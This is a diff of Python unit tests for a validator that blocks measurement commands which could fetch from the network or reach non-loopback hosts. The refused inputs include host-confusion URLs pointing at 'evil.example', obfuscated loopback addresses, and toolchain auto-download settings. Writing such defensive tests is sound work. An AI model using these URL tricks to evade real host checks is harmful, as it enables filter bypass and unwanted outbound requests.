+        # reads; only the scratch tool folders the playbook builds are allowed.
+        repo = "$B/perf/<build>"
+        for command in (
+            f'env -i PATH="$PATH" HOME="{repo}" curl -s http://127.0.0.1:3000/',
+            f"HOME={repo} curl -s http://127.0.0.1:3000/",
+            "HOME=$B/home/x node a.js",
+            "HOME=$B node a.js",
+            f"PROBE_MODULES={repo} node a.js",
+            f"PROBE_MODULES={repo}/node_modules node a.js",
+            "PROBE_MODULES=$B/perf-tools/../perf/x node a.js",
+            "PROBE_MODULES=$B/home node a.js",
+            f"CHROME_PATH={repo}/chromium lighthouse http://127.0.0.1/",
+            "CHROME_PATH=$B/perf/x/chrome lighthouse http://127.0.0.1/",
+            "CHROME_PATH=$B/browsers/chrome lighthouse http://127.0.0.1/",
+            f"TMPDIR={repo} node a.js",
+            "TMPDIR=$B/perf/x node a.js",
+            "TMPDIR=$B/tmp/../perf node a.js",
+        ):
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            'env -i PATH="$PATH" HOME="$B/home" curl -s http://127.0.0.1:3000/',
+            "HOME=$B/home curl -s http://127.0.0.1:3000/",
+            'env -i PATH="$PATH" HOME="$B/home" PROBE_MODULES="$B/perf-tools" node a.js',
+            "PROBE_MODULES=$B/perf-tools/node_modules node a.js",
+            "TMPDIR=$B/tmp node a.js",
+            "CHROME_PATH=$B/perf-tools/browsers/chromium-1200/chrome-linux/chrome lighthouse http://127.0.0.1/",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_cargo_runs_only_with_rustup_auto_install_off(self):
+        # A rust-toolchain file in the repo copy makes rustup download a
+        # toolchain before cargo starts; --offline does not stop that.
+        for command in (
+            "cargo bench --offline",
+            "cargo test --frozen",
+            "RUSTUP_AUTO_INSTALL=0 RUSTUP_AUTO_INSTALL=1 cargo bench --offline",
+            "RUSTUP_AUTO_INSTALL=1 RUSTUP_AUTO_INSTALL=0 cargo bench --offline",
+            "RUSTUP_AUTO_INSTALL=1 cargo bench --offline",
+            "RUSTUP_AUTO_INSTALL= cargo bench --offline",
+            "RUSTUP_TOOLCHAIN=stable RUSTUP_AUTO_INSTALL=0 cargo bench --offline",
+            "hyperfine 'cargo bench --offline'",
+        ):
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            "RUSTUP_AUTO_INSTALL=0 cargo bench --offline",
+            'env -i PATH="$PATH" HOME="$B/home" RUSTUP_AUTO_INSTALL=0 cargo test --frozen',
+            "hyperfine 'RUSTUP_AUTO_INSTALL=0 cargo bench --offline'",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_pnpm_and_go_run_only_with_their_no_fetch_settings(self):
+        # The repo's `packageManager` makes pnpm download itself and a missing
+        # dependency makes it install; GOPRIVATE sends a module past GOPROXY=off.
+        fetch = "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false"
+        for command in (
+            "pnpm start",
+            "pnpm exec lighthouse http://127.0.0.1:3000/",
+            "pnpm run bench",
+            'pnpm -C "$B/perf/<build>" start',
+            "pnpm_config_pm_on_fail=ignore pnpm start",
+            "pnpm_config_verify_deps_before_run=false pnpm start",
+            f"{fetch} pnpm_config_pm_on_fail=ignore pnpm start",
+            "pnpm_config_pm_on_fail=download pnpm_config_verify_deps_before_run=false pnpm start",
+            "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=install pnpm start",
+            f"{fetch} env -i pnpm start",
+            f"{fetch} env -i PATH=$PATH pnpm start",
+            f"hyperfine -p '{fetch} pnpm run build' 'pnpm run build'",
+            "GOPROXY=off go test ./...",
+            "GOPROXY=off GONOPROXY=github.com go test ./...",
+            "GOPROXY=off GONOPROXY=none GONOPROXY=github.com go test ./...",
+            "GONOPROXY=none GOPROXY=off GONOPROXY=github.com go test ./...",
+            "GONOPROXY=none go test ./...",
+            "GOPROXY=off GONOPROXY=none env -i go test ./...",
+            "hyperfine -N 'GOPROXY=off go test ./...'",
+        ):
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            f"{fetch} pnpm start",
+            "pnpm_config_verify_deps_before_run=false pnpm_config_pm_on_fail=ignore pnpm start",
+            f'{fetch} pnpm -C "$B/perf/<build>" run build',
+            f"{fetch} pnpm exec lighthouse http://127.0.0.1:3000/",
+            f"env -i PATH=$PATH {fetch} pnpm start",
+            f"hyperfine -p '{fetch} pnpm run build' '{fetch} pnpm start'",
+            "GOPROXY=off GONOPROXY=none go test ./...",
+            "GONOPROXY=none GOPROXY=off go build -o $B/bin/app ./cmd/app",
+            "env -i PATH=$PATH HOME=$B/home GOPROXY=off GONOPROXY=none go test ./...",
+            "hyperfine -N 'GOPROXY=off GONOPROXY=none go test ./...'",
+            "GOTOOLCHAIN=local go test -mod=vendor ./...",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_a_version_command_needs_the_same_no_fetch_settings(self):
+        # A packageManager, rust-toolchain or go.mod toolchain line in the repo
+        # makes even the version command download; other tools keep the shortcut.
+        fetch = "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false"
+        for command in (
+            "pnpm --version",
+            'cd "$B/perf/x"; pnpm --version',
+            'hyperfine "pnpm --version"',
+            "pnpm exec pnpm --version",
+            "pnpm_config_pm_on_fail=ignore pnpm --version",
+            "cargo --version",
+            "RUSTUP_AUTO_INSTALL=1 cargo --version",
+            'hyperfine "cargo --version"',
+            "go version",
+            "GOPROXY=off go version",
+            "GONOPROXY=none go version",
+            "GOTOOLCHAIN=auto go version",
+            'hyperfine "go version"',
+            "go --version",
+        ):
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            f"{fetch} pnpm --version",
+            f'cd "$B/perf/x"; {fetch} pnpm --version',
+            f"hyperfine '{fetch} pnpm --version'",
+            f"{fetch} pnpm exec pnpm --version",
+            "RUSTUP_AUTO_INSTALL=0 cargo --version",
+            "hyperfine 'RUSTUP_AUTO_INSTALL=0 cargo --version'",
+            "GOTOOLCHAIN=local go version",
+            "GOPROXY=off GONOPROXY=none go version",
+            "hyperfine 'GOTOOLCHAIN=local go version'",
+            "node --version",
+            "python3 --version",
+            "lighthouse --version",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_a_hyperfine_option_with_a_bad_value_names_the_value(self):
+        cases = (
+            ("hyperfine -r abc 'node a.js'", "hyperfine -r takes a number, not abc"),
+            (
+                "hyperfine --export-json -x 'node a.js'",
+                "hyperfine --export-json takes a file, not -x",
+            ),
+            ("hyperfine -Z 1 'node a.js'", "the hyperfine option -Z is not listed"),
+        )
+        for command, want in cases:
+            with self.subTest(command):
+                (reason,) = checks.measurement_refusals(command)
+                self.assertIn(want, reason)
+        self.assertEqual(checks.measurement_refusals("hyperfine -r 5 'node a.js'"), [])
+
+    def test_a_url_with_a_backslash_has_no_host(self):
+        url = "http://evil.example\\@127.0.0.1/"
+        self.assertIsNone(checks.url_host(url))
+        self.assertEqual(checks.command_hosts(f"curl '{url}'"), [None])
+        self.assertTrue(checks.non_local_hosts(f"```sh\ncurl '{url}'\n```\n"))
+        self.assertTrue(checks.validate_measurement(record(target=url)))
+
+    def test_every_allowlist_entry_has_a_rule(self):
+        # The tools that can fetch themselves need their settings even to print
+        # a version; `go` prints it with `go version`.
+        version = {
+            "pnpm": "pnpm_config_pm_on_fail=ignore "
+            "pnpm_config_verify_deps_before_run=false pnpm --version",
+            "cargo": "RUSTUP_AUTO_INSTALL=0 cargo --version",
+            "go": "GOTOOLCHAIN=local go version",
+        }
+        for key in checks.MEASUREMENT_ALLOWLIST:
+            name = "python3" if key == "python" else key
+            with self.subTest(key):
+                self.assertEqual(
+                    checks.measurement_refusals(version.get(key, f"{name} --version")),
+                    [],
+                )
+                self.assertTrue(checks.measurement_refusals(f"{name} --not-listed"))
+        self.assertLessEqual(checks.PNPM_BINS, set(checks.MEASUREMENT_ALLOWLIST))
+
+    def test_a_large_input_is_judged_quickly(self):
+        inputs = (
+            "a " * 50000,
+            "node a.js " + "--x=1 " * 20000,
+            "lighthouse http://127.0.0.1/ --chrome-flags='"
+            + "--headless " * 20000
+            + "x'",
+            "`" * 30000 + "x",
+            "<" * 20000 + "a" * 20000,
+            "; " * 30000,
+            "2>" * 30000,
+            "node a.js " + "1 > x " * 20000,
+            "curl " + "http://127.0.0.1/ " * 20000,
+            "<a>" * 30000,
+            "CHROME_PATH=/usr/" + "a/" * 30000 + "x lighthouse http://127.0.0.1/",
+            "'" * 50001,
+            "curl http://127.0.0.1:" + "9" * 50000,
+        )
+        started = time.monotonic()
+        for big in inputs:
+            checks.local_only_problems(
+                f"## Run\n\n```sh\n{big}\n```\nRun `{big[:2000]}` and {big}\n"
+            )
+        self.assertLess(time.monotonic() - started, 5)
+
+    def test_a_line_over_the_length_cap_is_refused_unread(self):
+        command = "node a.js " + "x" * checks.MAX_COMMAND
+        self.assertTrue(checks.measurement_refusals(command))
+        self.assertEqual(checks.measurement_refusals("node a.js " + "x" * 100), [])
+
+    def test_a_number_is_a_file_descriptor_only_when_it_touches_the_operator(self):
+        url = "http://127.0.0.1/"
+        for extra in (
+            "example.sh",
+            "1572395042",
+            "0x5db8d822",
+            "2130706433",
+            "intranet",
+        ):
+            with self.subTest(extra):
+                self.assertTrue(
+                    checks.measurement_refusals(f"curl -m 2 > /dev/null {extra} {url}")
+                )
+                self.assertTrue(
+                    checks.measurement_refusals(f"curl -m 2 >/dev/null {extra} {url}")
+                )
+        for command in (
+            "pnpm -C 2 >/dev/null dlx start",
+            "pnpm -C 2 > /dev/null dlx start",
+            "CHROME_PATH=/opt/homebrew/bin/wget lighthouse http://127.0.0.1/",
+            "curl http://2130706433/",
+            "curl http://0x7f000001/",
+            "curl http://0x7f.0.0.1/",
+        ):
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            "curl -m 2 http://127.0.0.1/ 2> /dev/null",
+            "curl -m 2 > /dev/null http://127.0.0.1/",
+            "node a.js 1 > /dev/null",
+            "sleep 2 > /dev/null",
+            "node a.js 2>&1",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_a_placeholder_at_the_edge_of_a_word_is_refused_where_a_tool_reads_it(
+        self,
+    ):
+        for command in REFUSED_ROUND2[
+            "a placeholder the shell would read as redirections"
+        ]:
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in (
+            'pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C "$B/perf/<build>" start',
+            "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C $B/perf/<build>/app start",
+            'CHROME_PATH="<chromium binary>" lighthouse http://127.0.0.1/',
+            "curl http://127.0.0.1:<port>/",
+            "node <probe folder>/probe.js --url http://127.0.0.1:<port>/ --out <file>",
+            "cd $B/perf/<build> && pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm start &",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+        text = (HERE / "playbook.md").read_text(encoding="utf-8")
+        # Setup commands are not on the allowlist; none may fail on a placeholder.
+        for command in checks.commands_of(text):
+            with self.subTest(command):
+                for reason in checks.measurement_refusals(command):
+                    self.assertNotIn("starts or ends its word", reason)
+
+    def test_a_loopback_url_has_one_shape(self):
+        allowed = (
+            "http://127.0.0.1/",
+            "https://localhost:8443/",
+            "http://127.255.255.254/x",
+            "http://[::1]:8080/x?y=1#z",
+            "http://localhost",
+            "http://127.0.0.1:<port>/",
+        )
+        refused = (
+            "http://2130706433/",
+            "http://0x7f000001/",
+            "http://0x7f.0.0.1/",
+            "http://0177.0.0.1/",
+            "http://127.0.0.01/",
+            "http://127.1/",
+            "http://127.0.0.256/",
+            "http://[::ffff:127.0.0.1]/",
+            "http://[0:0:0:0:0:0:0:1]/",
+            "http://[::1%25lo0]/",
+            "http://app.localhost/",
+            "http://localhost./",
+            "http://127.0.0.1./",
+            "http://LOCALHOST/",
+            "HTTP://127.0.0.1/",
+            "http://127.0.0.1@evil.example/",
+            "http://127.0.0.1:99999999/",
+            "http://１２７.0.0.1/",
+            "127.0.0.1",
+            "localhost:3000",
+            "//127.0.0.1/",
+        )
+        for url in allowed:
+            with self.subTest(url):
+                self.assertEqual(checks.measurement_refusals(f"curl '{url}'"), [])
+        for url in refused:
+            with self.subTest(url):
+                self.assertTrue(checks.measurement_refusals(f"curl '{url}'"))
+                self.assertTrue(checks.measurement_refusals(f"lighthouse '{url}'"))
+
+    def test_chrome_path_names_a_chrome_binary(self):
+        refused = [
+            c
+            for c in REFUSED_ROUND2[
+                "an environment value that names a binary or a host"
+            ]
+            if c.startswith("CHROME_PATH")
+        ]
+        allowed = [c for c in ALLOWED_ROUND2 if c.startswith("CHROME_PATH")]
+        self.assertGreaterEqual(len(refused), 15)
+        self.assertEqual(len(allowed), 8)
+        for command in refused:
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+        for command in allowed:
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_the_doc_commands_outside_setup_are_all_allowed_and_setup_still_fetches(
+        self,
+    ):
+        # The skill prescribes only allowlisted commands outside Setup (the Stop
+        # rule); Setup's installs are not on the allowlist and stay in Setup.
+        refused_in_setup: list[str] = []
+        for name in ("playbook.md", "SKILL.md"):
+            text = (HERE / name).read_text(encoding="utf-8")
+            setup, rest = checks.split_setup(text)
+            with self.subTest(name):
+                self.assertEqual(
+                    [
+                        c
+                        for c in checks.commands_of(rest)
+                        if checks.measurement_refusals(c)
+                    ],
+                    [],
+                )
+            refused_in_setup += [
+                c for c in checks.commands_of(setup) if checks.measurement_refusals(c)
+            ]
+        for needle in ("pnpm view", " add ", "playwright install", " install "):
+            with self.subTest(needle):
+                self.assertTrue(any(needle in f" {c} " for c in refused_in_setup))
 
 
 class CommandLineTests(unittest.TestCase):
@@ -1632,9 +3478,9 @@ class PlaybookTests(unittest.TestCase):
     def test_setup_is_a_declared_section_apart_from_the_measured_commands(self):
         setup, rest = checks.split_setup(self.PLAYBOOK)
         setup_commands = checks.commands_of(setup)
-        self.assertTrue(any(checks.network_commands(c) for c in setup_commands))
+        self.assertTrue(any(checks.measurement_refusals(c) for c in setup_commands))
         self.assertEqual(
-            [c for c in checks.commands_of(rest) if checks.network_commands(c)], []
+            [c for c in checks.commands_of(rest) if checks.measurement_refusals(c)], []
         )
         hosts = [h for c in checks.commands_of(rest) for h in checks.command_hosts(c)]
         self.assertIn("127.0.0.1", hosts)
